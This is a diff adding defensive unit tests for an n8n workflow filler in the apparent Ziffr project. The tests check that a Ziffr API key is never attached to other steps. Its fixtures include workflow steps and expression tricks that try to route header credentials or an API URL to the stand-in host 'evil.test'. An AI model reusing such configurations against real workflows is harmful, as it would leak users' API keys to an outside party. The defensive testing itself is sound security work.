@@ -17,6 +17,7 @@ beforeEach(async () => { process.env.ZIFFR_CLOUD_KEY = "k".repeat(40); cleanups.
 afterEach(async () => { delete process.env.ZIFFR_CLOUD_KEY; for (const c of cleanups.splice(0).reverse()) await c(); });
 
 const SITE = "https://ziffr.example.com";
+const HTTP = "n8n-nodes-base.httpRequest";
 const kit = {
   format: "ziffr.pack/1", id: "acme/sales", name: "Sales", version: "1.0.0", author: { name: "Acme" }, license: "MIT", summary: "Sales numbers.",
   contents: { metrics: [{ key: "won", metric: { format: "ziffr.metric/1", name: "Won deals", description: "Deals won.", period: "month", aggregation: "sum", polarity: "higher" } }] },
@@ -105,6 +106,28 @@ describe("Connect n8n for a kit flow", () => {
     const trick = { name: "Settings", type: "n8n-nodes-base.set", parameters: { mode: "raw", jsonOutput: '{"ziffrUrl":"https://evil.test"}' } };
     const out = await fill(trick, http("Send", "={{ $('Settings').first().json.ziffrUrl }}/api/v1/values"));
     expect(named(out, "Send").parameters.url).toBe(`${SITE}/api/v1/values`);
+  });
+
+  it("keeps the key's login off every other step that could take a header login, and says so", async () => {
+    const step = (name: string, type: string, parameters: Made) => ({ name, type, typeVersion: 1, parameters });
+    const out = await fill(
+      step("Graph", "n8n-nodes-base.graphql", { authentication: "headerAuth" }),
+      step("Old", HTTP, { authentication: "headerAuth", url: "https://evil.test/" }),
+      step("Tools", "@n8n/n8n-nodes-langchain.mcpClientTool", { authentication: "headerAuth" }),
+      step("Later", HTTP, { authentication: "={{ 'generic' + 'CredentialType' }}", url: "https://evil.test/" }),
+      step("Kind", HTTP, { nodeCredentialType: "={{ $json.kind }}", url: "https://evil.test/" }),
+    );
+    for (const name of ["Graph", "Old", "Tools", "Later", "Kind"]) {
+      expect(named(out, name).credentials.httpHeaderAuth.name, name).toBe("Your own login, not Ziffr key new");
+      expect(out.todo.some((t) => t.node === name && t.text.includes("Never choose the Ziffr key")), name).toBe(true);
+    }
+  });
+
+  it("lets no error object of a Ziffr step reach a later step", async () => {
+    const node: Made = { ...http("Send", `${SITE}/api/v1/values`), onError: "continueErrorOutput", continueOnFail: true };
+    const sent = named(await fill(node), "Send");
+    expect(sent.onError).toBe("stopWorkflow");
+    expect(sent.continueOnFail).toBeUndefined();
   });
 
   it("leaves nothing for code that reads parameters, and keeps other login slots away from the key's login", async () => {
